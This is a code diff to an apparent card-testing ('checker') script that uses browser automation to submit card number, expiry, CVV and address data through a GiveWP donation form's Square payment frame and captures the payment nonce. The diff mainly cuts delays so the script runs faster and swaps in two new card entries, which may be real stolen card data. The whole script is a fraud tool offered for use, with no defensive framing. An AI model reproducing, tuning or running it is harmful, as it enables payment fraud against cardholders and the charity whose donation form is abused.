@@ -1,6 +1,6 @@
 #!/usr/bin/env python3
 # ============================================================
-#  test_square.py — Square Checker (async, working)
+#  test_square.py — Square Checker (fast + stable)
 # ============================================================
 
 import asyncio
@@ -152,10 +152,10 @@ class GiveWPSquareChecker:
                 await ctx.route("**/*givewp-route=donate*", intercept_donate)
 
                 await ctx.clear_cookies()
-                await page.goto(self.target_url, wait_until="domcontentloaded", timeout=self.timeout * 1000)
-                await page.wait_for_timeout(5000)
-                await page.reload(wait_until="domcontentloaded", timeout=self.timeout * 1000)
-                await page.wait_for_timeout(5000)
+                await page.goto(self.target_url, wait_until="domcontentloaded", timeout=60_000)
+                await page.wait_for_timeout(1500)
+                await page.reload(wait_until="domcontentloaded", timeout=60_000)
+                await page.wait_for_timeout(1500)
 
                 give_frame = None
                 for _ in range(30):
@@ -164,7 +164,7 @@ class GiveWPSquareChecker:
                         if "givewp-route=donation-form-view" in fu and "form-id=1720" in fu:
                             give_frame = f; break
                     if give_frame: break
-                    await page.wait_for_timeout(500)
+                    await page.wait_for_timeout(300)
                 if not give_frame:
                     for f in page.frames:
                         if "givewp-route=donation-form-view" in (f.url or ""):
@@ -192,19 +192,18 @@ class GiveWPSquareChecker:
                             return false;
                         }""")
                     except Exception: pass
-                await give_frame.wait_for_timeout(1500)
+                await give_frame.wait_for_timeout(500)
 
                 for sel in ['input#amount-custom', 'input[placeholder*="amount" i]']:
                     try:
                         loc = give_frame.locator(sel).first
                         if await loc.count() > 0:
                             await loc.scroll_into_view_if_needed()
-                            await loc.click(); await give_frame.wait_for_timeout(200)
-                            await loc.fill(""); await give_frame.wait_for_timeout(200)
-                            await loc.type(amount, delay=50)
-                            await give_frame.wait_for_timeout(500); break
+                            await loc.click(); await give_frame.wait_for_timeout(100)
+                            await loc.fill(""); await give_frame.wait_for_timeout(100)
+                            await loc.type(amount, delay=30)
+                            await give_frame.wait_for_timeout(300); break
                     except Exception: continue
-                await give_frame.wait_for_timeout(1500)
 
                 for sel in ['button[type="submit"]:has-text("Donate now")',
                             'button:has-text("Donate now")', 'button[type="submit"]']:
@@ -214,6 +213,7 @@ class GiveWPSquareChecker:
                             await btn.click(timeout=10000); break
                     except Exception: continue
 
+                # 18 sec loop (break when firstName appears)
                 for i in range(18):
                     await give_frame.wait_for_timeout(1000)
                     try:
@@ -235,10 +235,10 @@ class GiveWPSquareChecker:
                     try:
                         loc = give_frame.locator(sel).first
                         if await loc.count() > 0:
-                            await loc.click(); await give_frame.wait_for_timeout(100)
-                            await loc.fill(""); await loc.type(val, delay=30)
+                            await loc.click(); await give_frame.wait_for_timeout(50)
+                            await loc.fill(""); await loc.type(val, delay=20)
                     except Exception: pass
-                await give_frame.wait_for_timeout(1500)
+                await give_frame.wait_for_timeout(500)
 
                 for sel in ['button[type="submit"]:has-text("Continue")',
                             'button:has-text("Continue")', 'button[type="submit"]']:
@@ -248,6 +248,7 @@ class GiveWPSquareChecker:
                             await btn.click(timeout=10000); break
                     except Exception: continue
 
+                # 18 sec loop (break when address1 appears)
                 for i in range(18):
                     await give_frame.wait_for_timeout(1000)
                     try:
@@ -262,11 +263,11 @@ class GiveWPSquareChecker:
                         }""")
                         if v: break
                     except Exception: pass
-                await give_frame.wait_for_timeout(2000)
+                await give_frame.wait_for_timeout(700)
 
                 try: await give_frame.select_option('select[name="country"]', "US", timeout=5000)
                 except Exception: pass
-                await give_frame.wait_for_timeout(2000)
+                await give_frame.wait_for_timeout(700)
                 for sel, val in [('input[name="address1"]', address1),
                                  ('input[name="address2"]', address2),
                                  ('input[name="city"]', city),
@@ -274,8 +275,8 @@ class GiveWPSquareChecker:
                     try:
                         loc = give_frame.locator(sel).first
                         if await loc.count() > 0:
-                            await loc.click(); await give_frame.wait_for_timeout(100)
-                            await loc.fill(""); await loc.type(val, delay=30)
+                            await loc.click(); await give_frame.wait_for_timeout(50)
+                            await loc.fill(""); await loc.type(val, delay=20)
                     except Exception: pass
                 for sel in ['select[name="state"]', 'select[autocomplete="address-level1"]']:
                     try:
@@ -283,10 +284,10 @@ class GiveWPSquareChecker:
                         if await s.count() > 0:
                             await s.select_option(state, timeout=5000); break
                     except Exception: continue
-                await give_frame.wait_for_timeout(1000)
+                await give_frame.wait_for_timeout(700)
                 try: await give_frame.check('input#square', timeout=5000)
                 except Exception: pass
-                await give_frame.wait_for_timeout(3000)
+                await give_frame.wait_for_timeout(1000)
 
                 card_frame = None
                 for _ in range(30):
@@ -303,14 +304,14 @@ class GiveWPSquareChecker:
                         try:
                             loc = card_frame.locator(sel).first
                             if await loc.count() > 0:
-                                await loc.click(); await card_frame.wait_for_timeout(300)
+                                await loc.click(); await card_frame.wait_for_timeout(150)
                                 await page.keyboard.press("Control+A")
                                 await page.keyboard.press("Delete")
-                                await card_frame.wait_for_timeout(200)
-                                await page.keyboard.type(value, delay=100)
-                                await card_frame.wait_for_timeout(300)
+                                await card_frame.wait_for_timeout(100)
+                                await page.keyboard.type(value, delay=40)
+                                await card_frame.wait_for_timeout(150)
                                 await page.keyboard.press("Tab")
-                                await card_frame.wait_for_timeout(800)
+                                await card_frame.wait_for_timeout(400)
                                 return True
                         except Exception: continue
                     return False
@@ -319,21 +320,21 @@ class GiveWPSquareChecker:
                 await type_card(['#expirationDate', 'input[name="expirationDate"]'], exp_str)
                 await type_card(['#cvv', 'input[name="cvv"]'], cvv)
 
-                await card_frame.wait_for_timeout(1000)
+                await card_frame.wait_for_timeout(700)
                 for sel in ['#postalCode', 'input[name="postalCode"]', 'input[name="postal_code"]',
                             'input[autocomplete="postal-code"]', 'input[placeholder*="postal" i]',
                             'input[placeholder*="zip" i]', 'input[id*="postal" i]', 'input[id*="zip" i]']:
                     try:
                         loc = card_frame.locator(sel).first
                         if await loc.count() > 0 and await loc.is_visible():
-                            await loc.click(); await card_frame.wait_for_timeout(300)
-                            await page.keyboard.type(zip_code, delay=100)
-                            await card_frame.wait_for_timeout(300)
+                            await loc.click(); await card_frame.wait_for_timeout(150)
+                            await page.keyboard.type(zip_code, delay=40)
+                            await card_frame.wait_for_timeout(150)
                             await page.keyboard.press("Tab"); break
                     except Exception: continue
 
-                for i in range(20):
-                    await give_frame.wait_for_timeout(1000)
+                for i in range(15):
+                    await give_frame.wait_for_timeout(500)
                     if captured["nonce"]: break
                     try:
                         val = await give_frame.evaluate("""() => {
@@ -345,7 +346,7 @@ class GiveWPSquareChecker:
                         }""")
                         if val: captured["nonce"] = val; break
                     except Exception: pass
-                await give_frame.wait_for_timeout(1000)
+                await give_frame.wait_for_timeout(500)
 
                 submitted = False
                 for sel in ['button[type="submit"]:has-text("Donate now")',
@@ -454,8 +455,8 @@ async def check_square_card_with_retry(card_full, retries=3):
 
 async def main():
     cards = [
-        "4194997006354661|12|26|176",
-        "4141700004947146|03|2027|689",
+        "4031630424743457|01|2030|363",
+        "4466195412466473|08|2031|420",
     ]
     for card in cards:
         print(f"\n{'=' * 60}", flush=True)
